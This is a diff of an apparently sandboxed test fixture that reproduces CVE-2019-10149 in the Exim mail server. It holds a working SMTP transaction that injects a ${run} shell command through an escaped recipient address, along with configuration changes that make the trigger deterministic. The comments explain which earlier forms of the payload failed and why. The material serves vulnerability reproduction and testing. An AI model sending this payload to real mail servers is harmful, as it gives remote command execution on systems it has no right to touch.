@@ -346,21 +346,26 @@ sleep 400 & wait $!
 P7_TCP_ON = b"tcp-on 25"
 P7_PROBE_SMTP = (b"EHLO p7\r\nMAIL FROM:<a@sovereign.p7>\r\n"
                  b"RCPT TO:<probe@sovereign.p7>\r\nDATA\r\n\r\n.\r\nQUIT\r\n")
-# The canonical CVE-2019-10149 recipient (as published by Qualys): exim
-# expands ${...} inside a recipient address while routing it, so ${run}
-# executes the command during the daemon's own delivery. Run 50698965618:
-# the bare-pipe form is rejected 501 'missing or malformed local part'.
-# Run 50701394248: a quoted ${run} argument is also 501 — the SMTP address
-# parser rejects quote bytes in the local part. The Qualys form encodes
-# space, quote and '>' as \x.. escapes, which survive both the recipient
-# parser (exim decodes them into the routing expansion) and the ${run}
-# argument split (transport_set_up_command dequotes "..." arguments).
-P7_EXPLOIT_SMTP = (b"MAIL FROM:<a@b>\r\n"
+# The canonical CVE-2019-10149 transaction (Qualys 'The Return of the WIZard',
+# 2019-06-05): the vulnerable expansion lives in deliver_message() and only
+# runs when process_recipients != RECIP_ACCEPT, which the published loop
+# counter reaches after received_headers_max Received headers; the recipient
+# domain must be one of exim's local domains. The transaction encodes space,
+# quote and '>' as \x.. expansion escapes (raw quotes/spaces are 501 per runs
+# 50698965618/50701394248). To fit the 128-byte host transaction bound the
+# config lowers received_headers_max to 1 (the published trigger is a
+# quantity, and one header is equally deterministic) and adds the one-byte
+# local domain 'l'.
+P7_EXPLOIT_SMTP = (b"MAIL FROM:<a>\r\n"
                    rb"RCPT TO:<${run{\x2Fbin\x2Fsh\x20-c\x20\x22id"
-                   rb"\x3E\x2Fscratch\x2Frce-sentinel\x22}}@b>" + b"\r\n"
-                   b"DATA\r\n\r\n.\r\nQUIT\r\n")
+                   rb"\x3E\x2Fscratch\x2Frce-sentinel\x22}}@l>" + b"\r\n"
+                   b"DATA\r\nReceived:x\r\n.\r\n")
 P7_COND = (b"""primary_hostname = sovereign.p7
-domainlist local_domains = @ : localhost
+domainlist local_domains = @ : localhost : l
+# Received-headers loop counter: 1 makes the CVE-2019-10149 trigger
+# deterministic within the 128-byte host transaction bound (one Received
+# header in the exploit transactions DATA).
+received_headers_max = 1
 spool_directory = /scratch/spool
 log_file_path = /scratch/%s
 # The fixture relay writes the whole transaction before reading any reply;
